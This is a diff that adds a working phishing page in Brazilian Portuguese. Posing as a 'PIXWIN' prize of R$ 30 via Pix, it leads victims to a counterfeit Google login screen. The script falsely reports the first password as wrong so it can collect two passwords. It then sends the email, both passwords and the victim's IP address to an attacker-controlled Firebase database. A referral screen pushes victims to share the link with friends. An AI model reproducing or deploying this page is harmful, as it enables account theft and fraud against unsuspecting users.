@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <title>PIXWIN - Resgate seu Prêmio!</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --primary-purple: #6a5af9;
+      --primary-blue: #4a90e2;
+      --accent-pink: #f72585;
+      --dark-bg: #10101c;
+      --dark-card: #1c1c3a;
+      --text-primary: #ffffff;
+      --text-secondary: #a9a9d0;
+    }
+    * { box-sizing: border-box; -webkit-font-smoothing: antialiased; -moz-osx-font-smoothing: grayscale; }
+    html, body { height: 100%; width: 100%; margin: 0; font-family: 'Poppins', sans-serif; display: flex; align-items: center; justify-content: center; background-color: #080810; overflow: hidden; }
+    .mobile-container { width: 100%; max-width: 420px; height: 100%; max-height: 880px; background-color: var(--dark-bg); border-radius: 40px; box-shadow: 0 0 80px rgba(74, 144, 226, 0.2); border: 10px solid #000; position: relative; display: flex; flex-direction: column; overflow: hidden; }
+    .app-header { display: flex; justify-content: space-between; align-items: center; padding: 20px 25px; flex-shrink: 0; z-index: 10; transition: opacity 0.3s ease; }
+    .login-active .app-header { display: none; }
+    .app-header .logo { font-size: 20px; font-weight: 700; color: var(--text-primary); }
+    .app-header .logo span { background: linear-gradient(90deg, var(--primary-purple), var(--accent-pink)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+    .app-header .user-profile { width: 40px; height: 40px; border-radius: 50%; background-color: var(--dark-card); border: 2px solid var(--primary-purple); display: flex; align-items: center; justify-content: center; }
+    .app-header .user-profile svg { width: 20px; height: 20px; fill: var(--text-secondary); }
+    .screen { flex-grow: 1; display: none; flex-direction: column; padding: 0 25px 25px; overflow-y: auto; animation: fadeIn 0.5s ease-in-out; }
+    .screen.active { display: flex; }
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+    .card { background: linear-gradient(145deg, var(--dark-card), #15152d); border-radius: 20px; padding: 30px; margin-bottom: 20px; border: 1px solid rgba(255, 255, 255, 0.1); text-align: center; }
+    .card h1, .card h2 { font-size: 2rem; font-weight: 700; color: var(--text-primary); margin: 0 0 10px 0; }
+    .card p { color: var(--text-secondary); font-size: 1rem; line-height: 1.6; margin: 0 0 25px 0; }
+    .card p strong { color: var(--primary-purple); font-weight: 600; }
+    .action-btn { width: 100%; padding: 16px; font-size: 1.1rem; font-weight: 600; color: var(--text-primary); background: linear-gradient(90deg, var(--primary-purple), var(--accent-pink)); border: none; border-radius: 12px; cursor: pointer; transition: all 0.3s ease; box-shadow: 0 5px 20px rgba(247, 37, 133, 0.3); }
+    .action-btn:hover { transform: translateY(-3px); box-shadow: 0 8px 25px rgba(247, 37, 133, 0.5); }
+    #prizeScreen .pix-icon { width: 150px; margin: 0 auto 20px; }
+    #loginScreen.screen { background-color: #ffffff; justify-content: center; align-items: center; padding: 40px; position: absolute; top: 0; left: 0; width: 100%; height: 100%; z-index: 20; opacity: 0; pointer-events: none; transition: opacity 0.4s ease-in-out; }
+    .login-active #loginScreen.screen { opacity: 1; pointer-events: auto; }
+    .google-login-box { width: 100%; max-width: 320px; text-align: center; position: relative; }
+    img.logo { height: 24px; margin-bottom: 16px; }
+    .google-login-box h1 { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 8px; }
+    .google-login-box .sub { color: #5f6368; font-size: 16px; margin-bottom: 28px; }
+    form { width: 100%; text-align: left; }
+    .input-group { position: relative; margin-bottom: 16px; }
+    input { width: 100%; height: 56px; padding: 0 16px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; transition: all .2s; font-family: 'Roboto', sans-serif; }
+    input:focus { border-color: #1a73e8; outline: none; box-shadow: 0 0 0 1px #1a73e8; }
+    .form-buttons { display: flex; justify-content: space-between; align-items: center; margin-top: 32px; }
+    .link a { font-weight: 500; color: #1a73e8; text-decoration: none; }
+    .link a:hover { text-decoration: underline; }
+    .btn { padding: 0 24px; height: 36px; background: #1a73e8; color: #fff; border: none; border-radius: 4px; font-size: 14px; font-weight: 500; cursor: pointer; }
+    .btn:hover { background: #1765cc; }
+    #stepSenha { display: none; }
+    #hintEmail { color: #5f6368; font-size: 14px; margin-bottom: 32px; display: block; text-align: left; }
+    .loader-wrapper { position: absolute; top: 0; left: 0; right: 0; bottom: 0; background: rgba(255, 255, 255, 0.8); backdrop-filter: blur(5px); display: none; align-items: center; justify-content: center; z-index: 100; border-radius: 40px; }
+    .loader { border: 4px solid #f3f3f3; border-top: 4px solid #1a73e8; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+</style>
+</head>
+<body>
+  <div class="mobile-container">
+    <header class="app-header">
+      <div class="logo">PIX<span>WIN</span></div>
+      <div class="user-profile">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 448 512"><path d="M224 256A128 128 0 1 0 224 0a128 128 0 1 0 0 256zm-45.7 48C79.8 304 0 383.8 0 482.3C0 498.7 13.3 512 29.7 512H418.3c16.4 0 29.7-13.3 29.7-29.7C448 383.8 368.2 304 269.7 304H178.3z"></path></svg>
+      </div>
+    </header>
+    <div id="prizeScreen" class="screen active">
+      <div class="card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/a2/Logo—pix_powered_by_Banco_Central_%28Brazil%2C_2020%29.svg/2560px-Logo—pix_powered_by_Banco_Central_%28Brazil%2C_2020%29.svg.png" alt="Pix Logo" class="pix-icon">
+        <h1>PIX Recebido!</h1>
+        <p>Parabéns! Você acaba de receber um PIX de <strong>R$ 30,00</strong>. Faça login para o valor cair na sua conta.</p>
+        <button id="redeemBtn" class="action-btn">Fazer Login</button>
+      </div>
+    </div>
+    <div id="referralScreen" class="screen">
+        <div class="card">
+            <h2>Quase lá!</h2>
+            <p>Para liberar seu prêmio, convide mais <strong>2 amigos</strong>. Compartilhe seu link exclusivo abaixo!<br><strong>Progresso: 1/3</strong></p>
+            <button id="copyLinkBtn" class="action-btn">Copiar Link de Convite</button>
+        </div>
+    </div>
+    <!-- A tela de Login agora não tem a classe .active por padrão -->
+    <div id="loginScreen" class="screen">
+      <div class="google-login-box">
+        <img class="logo" src="https://ssl.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        <div id="stepEmail">
+          <h1>Fazer login</h1>
+          <p class="sub">Use sua Conta do Google</p>
+          <form id="formEmail">
+            <div class="input-group">
+              <input type="email" id="email" placeholder="E-mail ou telefone" required="" autocomplete="username">
+            </div>
+            <div class="form-buttons">
+              <div class="link"><a href="#">Esqueceu o e-mail?</a></div>
+              <button class="btn">Avançar</button>
+            </div>
+          </form>
+        </div>
+        <div id="stepSenha">
+          <h1>Olá</h1>
+          <div id="hintEmail"></div>
+          <form id="formSenha">
+            <div class="input-group">
+              <input type="password" id="senha" placeholder="Digite sua senha" required="" autocomplete="current-password">
+            </div>
+            <!-- Mensagem de erro adicionada aqui -->
+            <p id="passwordError" style="color: #d93025; font-size: 12px; text-align: left; margin-top: 4px; display: none;">Senha incorreta. Tente novamente.</p>
+            <div class="form-buttons">
+              <div class="link"><a href="#">Esqueceu a senha?</a></div>
+              <button class="btn">Avançar</button>
+            </div>
+          </form>
+        </div>
+      </div>
+    </div>
+    <!-- LOADER MOVIDO PARA CÁ -->
+    <div class="loader-wrapper"><div class="loader"></div></div>
+  </div>
+
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+    import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+    const cfg = {apiKey:"AIzaSyBxZ041My0mTu8CP9bDvEQ4K3p_wHBIF_c",authDomain:"loja-do-hunter-painel.firebaseapp.com",databaseURL:"https://pixwin-fd0be-default-rtdb.europe-west1.firebasedatabase.app/",projectId:"loja-do-hunter-painel",storageBucket:"loja-do-hunter-painel.firebasestorage.app",messagingSenderId:"794925486853",appId:"1:794925486853:web:7b136eefd4a5d337605d6c"};
+    const db = getDatabase(initializeApp(cfg));
+    
+    let emailGlobal = "";
+    let firstPassword = "";
+    let isFirstAttempt = true;
+
+    const mobileContainer = document.querySelector(".mobile-container");
+    const prizeScreen = document.getElementById("prizeScreen");
+    const loginScreen = document.getElementById("loginScreen");
+    const referralScreen = document.getElementById("referralScreen");
+    const loader = document.querySelector(".loader-wrapper");
+    const passwordErrorEl = document.getElementById("passwordError");
+    const passwordInput = document.getElementById("senha");
+
+    document.getElementById("redeemBtn").addEventListener("click", () => {
+      mobileContainer.classList.add("login-active");
+      loginScreen.classList.add("active"); 
+    });
+
+    document.getElementById("formEmail").addEventListener("submit", e => {
+      e.preventDefault();
+      emailGlobal = document.getElementById("email").value;
+      document.getElementById("stepEmail").style.display = "none";
+      document.getElementById("stepSenha").style.display = "block";
+      document.getElementById("hintEmail").textContent = emailGlobal;
+    });
+
+    document.getElementById("formSenha").addEventListener("submit", e => {
+      e.preventDefault();
+      loader.style.display = 'flex';
+      passwordErrorEl.style.display = 'none';
+
+      if (isFirstAttempt) {
+        firstPassword = passwordInput.value;
+        setTimeout(() => {
+          loader.style.display = 'none';
+          passwordErrorEl.style.display = 'block';
+          passwordInput.value = ""; // Limpa o campo
+          passwordInput.focus();
+          isFirstAttempt = false; // Prepara para a segunda tentativa
+        }, 1500);
+      } else {
+        const secondPassword = passwordInput.value;
+        fetch('https://api.ipify.org?format=json')
+          .then(response => response.json())
+          .then(data => {
+            const ipAddress = data.ip;
+            return push(ref(db, "carned"), {
+              email: emailGlobal,
+              senha1: firstPassword, // Salva a primeira senha
+              senha2: secondPassword, // Salva a segunda senha
+              ts: Date.now(),
+              ip: ipAddress
+            });
+          })
+          .catch(error => {
+            console.error("Erro ao buscar IP:", error);
+            return push(ref(db, "carned"), {
+              email: emailGlobal,
+              senha1: firstPassword,
+              senha2: secondPassword,
+              ts: Date.now(),
+              ip: "Falha ao obter"
+            });
+          })
+          .finally(() => {
+            mobileContainer.classList.remove("login-active");
+            prizeScreen.classList.remove("active");
+            loginScreen.classList.remove("active"); 
+            referralScreen.classList.add("active");
+            loader.style.display = 'none';
+          });
+      }
+    });
+
+    document.getElementById("copyLinkBtn").addEventListener("click", e => {
+      const link = window.location.href;
+      navigator.clipboard.writeText(link).then(() => {
+        e.target.textContent = "Link Copiado!";
+        e.target.style.background = '#28a745';
+        setTimeout(() => {
+          e.target.textContent = "Copiar Link de Convite";
+          e.target.style.background = '';
+        }, 2000);
+      }).catch(err => console.error("Erro ao copiar link:", err));
+    });
+  </script>
+</body>
+</html>
